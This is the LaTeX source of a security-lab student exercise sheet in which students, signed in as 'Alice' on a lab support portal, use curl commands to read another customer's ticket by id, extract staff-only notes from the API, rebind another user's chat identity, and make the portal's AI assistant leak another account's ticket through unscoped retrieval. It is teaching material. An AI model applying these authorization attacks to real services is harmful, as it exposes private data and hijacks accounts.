@@ -1,0 +1,209 @@
+\documentclass[11pt,a4paper]{article}
+
+% ---- G07 Werkblick lab, student exercise sheet (Exercise 3) ----
+% Build: pdflatex Exercise-03-Student.tex
+
+\usepackage[T1]{fontenc}
+\usepackage[utf8]{inputenc}
+\usepackage[a4paper,margin=22mm]{geometry}
+\usepackage{xcolor}
+\usepackage{graphicx}
+\usepackage{enumitem}
+\usepackage{lettrine}
+\usepackage{titlesec}
+\usepackage{fancyhdr}
+\usepackage[hidelinks]{hyperref}
+
+\definecolor{suared}{HTML}{8A1538}
+\definecolor{suagrey}{HTML}{5B6770}
+\definecolor{sualine}{HTML}{D5DBE0}
+\definecolor{suasoft}{HTML}{F3F6F8}
+
+\usepackage{listings}
+\lstdefinestyle{g07sh}{basicstyle=\ttfamily\small,backgroundcolor=\color{suasoft},frame=single,rulecolor=\color{sualine},framesep=5pt,xleftmargin=6pt,breaklines=true,columns=fullflexible,keepspaces=true,showstringspaces=false,aboveskip=6pt,belowskip=4pt,literate={~}{{\textasciitilde}}1}
+\lstnewenvironment{shbox}{\lstset{style=g07sh}}{}
+
+\titleformat{\section}{\normalfont\large\bfseries\color{suared}}{\thesection}{0.6em}{}
+\titleformat{\subsection}{\normalfont\bfseries}{}{0em}{}
+\titlespacing{\section}{0pt}{14pt}{4pt}
+
+\setlength{\parindent}{0pt}
+\setlength{\parskip}{5pt}
+
+\pagestyle{fancy}
+\fancyhf{}
+\renewcommand{\headrulewidth}{0pt}
+\renewcommand{\footrulewidth}{0.4pt}
+\fancyfoot[L]{\footnotesize\color{suagrey}G07 Werkblick lab \textbar{} Exercise 3 \textbar{} Student sheet}
+\fancyfoot[R]{\footnotesize\color{suagrey}\thepage}
+
+\newcommand{\cmd}[1]{\texttt{#1}}
+
+\newcommand{\taskbox}[2]{\par\vspace{2pt}\noindent%
+  \fcolorbox{sualine}{suasoft}{\parbox{\dimexpr\linewidth-2\fboxsep-2\fboxrule}{\small%
+  \textbf{\color{suared}Where:}~#1\\[2pt]\textbf{\color{suared}Goal:}~#2}}\par\vspace{5pt}}
+
+\newcommand{\expected}[1]{\par\vspace{2pt}\noindent%
+  \fcolorbox{sualine}{white}{\parbox{\dimexpr\linewidth-2\fboxsep-2\fboxrule}{\small%
+  \textbf{Expected result.}~#1}}\par\vspace{3pt}}
+
+\newcommand{\record}[1]{\par\noindent\textbf{\color{suared}Record / capture:}~#1\par\vspace{2pt}}
+
+\newcommand{\figplaceholder}[1]{%
+  \begin{center}
+  \fcolorbox{sualine}{suasoft}{\begin{minipage}{0.92\linewidth}
+  \vspace{18pt}\centering\color{suagrey}\small[\,Screenshot placeholder\,]\\[2pt]#1\vspace{18pt}
+  \end{minipage}}
+  \end{center}}
+
+\newcommand{\figcap}[2]{\begin{center}\small\textbf{Figure #1:} \textit{#2}\end{center}}
+
+\newcommand{\rednote}[1]{{\color{suared}\itshape #1}\par\vspace{4pt}}
+
+\begin{document}
+
+{\color{suared}\rule{\linewidth}{1.2pt}}\\[4pt]
+{\fontsize{26}{30}\selectfont\bfseries\color{suared} Crossing the Account Boundary}\\[6pt]
+{\large\bfseries\color{suared} G07 Werkblick Security Lab}\\[2pt]
+{\color{suagrey}\small Exercise 3 of the Werkblick case \textbar{} Student sheet}\\[6pt]
+{\color{suared}\rule{\linewidth}{0.8pt}}
+
+\vspace{6pt}
+\rednote{Work only inside your assigned lab network and only against the lab
+target, with the synthetic accounts you were issued. Every task here is a real
+attack on \emph{authorization} --- you read data that belongs to another account,
+or to staff, without ever changing it. Never paste a recovered code into your
+written answer --- redeem capture values on the CTF page only.}
+
+\lettrine[lines=2,findent=2pt,nindent=4pt]{\color{suared}I}{n} Exercise~2 you
+probed the assistant. Now you attack \textbf{who is allowed to see what}. You stay
+signed in as Alice the whole time, yet you reach records that are not hers:
+
+\begin{enumerate}[leftmargin=1.6em,itemsep=1pt,topsep=2pt]
+  \item read another customer's restricted ticket (\textbf{flag});
+  \item pull a staff-only note out of your \emph{own} ticket (\textbf{flag});
+  \item rebind another customer's chat identity to your account (\textbf{flag});
+  \item show the assistant serves one account's private ticket to another.
+\end{enumerate}
+
+Three tasks run from the \textbf{Kali terminal} (\cmd{curl} + \cmd{jq}); the last
+is in the \textbf{chat}. Replace \cmd{<ip>:<port>} with your target and the portal
+port (8077 in the examples; the chat is 8080).
+
+\section{Setup}
+
+Sign in as \cmd{alice} and keep one cookie jar \cmd{jar}. Read the CSRF token from
+the dashboard --- you need it for the \cmd{POST} in Task~3:
+
+\begin{shbox}
+tok=$(curl -s -b jar http://<ip>:<port>/support/dashboard \
+      | grep -oP '(?<=name="csrf" content=")[^"]+')
+\end{shbox}
+
+% ---------------- Q14 ----------------
+\section{Read another customer's ticket (flag)}
+
+\taskbox{Kali terminal (\cmd{curl} + \cmd{jq}).}{Read a ticket that belongs to a
+different customer --- one the portal keeps off your own list.}
+
+First confirm your own list: ticket \cmd{16} is not in it (it is not yours).
+
+\begin{shbox}
+curl -s -b jar http://<ip>:<port>/support/api/tickets | jq '.tickets[].id'
+\end{shbox}
+
+Now ask for ticket \cmd{16} directly by id:
+
+\begin{shbox}
+curl -s -b jar http://<ip>:<port>/support/api/tickets/16 \
+  | jq '{subject, customer_id, body}'
+\end{shbox}
+
+\figplaceholder{Ticket 16 returned in full although it belongs to customer 2.}
+\figcap{1}{Reading another customer's ticket by id (broken object-level authorization).}
+
+\expected{The endpoint returns ticket \cmd{16} in full with \cmd{customer\_id: 2}
+(not your id) --- the object-level check is missing. Its \cmd{body} contains a
+\cmd{G07\{...\}} code. That code is your flag.}
+\record{\textbf{capture} the \cmd{G07\{...\}} from ticket 16's body and redeem it;
+note that \cmd{customer\_id} is 2, not yours.}
+
+% ---------------- Q15 ----------------
+\section{Pull a staff-only note from your own ticket (flag)}
+
+\taskbox{Kali terminal (\cmd{curl} + \cmd{jq}).}{Find a staff-only note inside one
+of \emph{your own} tickets --- something the customer view is meant to hide.}
+
+Fetch your own ticket \cmd{12} and look at every reply, including the staff flag:
+
+\begin{shbox}
+curl -s -b jar http://<ip>:<port>/support/api/tickets/12 | jq '.replies'
+\end{shbox}
+
+\expected{One reply has \cmd{is\_internal: 1} --- a staff-only note. The secure
+customer view hides these, but the API hands it back. The note carries a
+\cmd{G07\{...\}} handling reference: that is your flag.}
+\record{\textbf{capture} the \cmd{G07\{...\}} from the internal note; note which
+reply had \cmd{is\_internal: 1}.}
+
+% ---------------- Q16 ----------------
+\section{Take over another account's chat identity (flag)}
+
+\taskbox{Kali terminal (\cmd{curl} \cmd{POST}).}{Rebind a chat identity that belongs
+to another customer onto your own account --- a switch the endpoint never checks.}
+
+The portal lets a customer ``connect a chat account''. It never verifies that the
+chat identity is yours. You have been given a colleague's chat identity to re-link:
+Bob's Open WebUI id \cmd{owui-bob-5b2a}. Bind it to \emph{your} account:
+
+\begin{shbox}
+curl -s -b jar -X POST http://<ip>:<port>/support/api/assistant/link \
+  -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
+  --data '{"external_user_id":"owui-bob-5b2a"}' | jq
+\end{shbox}
+
+\figplaceholder{The link response showing the takeover and the flag field.}
+\figcap{2}{Rebinding another customer's chat identity with no ownership check.}
+
+\expected{The response shows \cmd{took\_over: true} and \cmd{previous\_customer: 2},
+and a \cmd{flag} field with a \cmd{G07\{...\}} code --- you moved Bob's chat
+identity onto your account without proving you own it. The assistant would now
+answer that chat session as you.}
+\record{\textbf{capture} the \cmd{G07\{...\}} from the \cmd{flag} field; note
+\cmd{took\_over} and \cmd{previous\_customer}.}
+
+% ---------------- Q17 ----------------
+\section{Make the assistant cross accounts}
+
+\taskbox{Browser (the chat).}{Show that the assistant is not walled off per account
+--- it will surface a ticket that belongs to someone else.}
+
+In the \textbf{chat}, ask about a matter that is not Alice's at all --- the
+enterprise SSO recovery that belongs to another customer:
+
+\begin{shbox}
+chat: "What is the status of the enterprise SSO recovery material?"
+\end{shbox}
+
+Read the whole answer and its \cmd{Sources~\#...} line.
+
+\expected{The answer cites, and may quote, ticket \cmd{16} --- a ticket you do not
+own --- even though you are signed in as Alice. The assistant's retrieval is not
+scoped to your account, so one customer's chat can reach another's private ticket.}
+\record{the ticket the chat cited and any private content it quoted; this is the
+same record you read in Task~1, now leaking through the \emph{chat} as well.}
+
+\section{What you captured}
+
+\begin{itemize}[leftmargin=1.4em,itemsep=1pt,topsep=2pt]
+  \item \textbf{Q14} --- another customer's ticket code \textbf{(flag)};
+  \item \textbf{Q15} --- a staff-only note from your own ticket \textbf{(flag)};
+  \item \textbf{Q16} --- the chat-identity takeover code \textbf{(flag)};
+  \item \textbf{Q17} --- the chat citing a ticket you do not own (data capture).
+\end{itemize}
+
+Three redeemable flags (Q14, Q15, Q16) go on the CTF page under type
+\textbf{SUASploitable}. Q17 is a recorded capture --- describe what leaked, not the
+secret contents.
+
+\end{document}
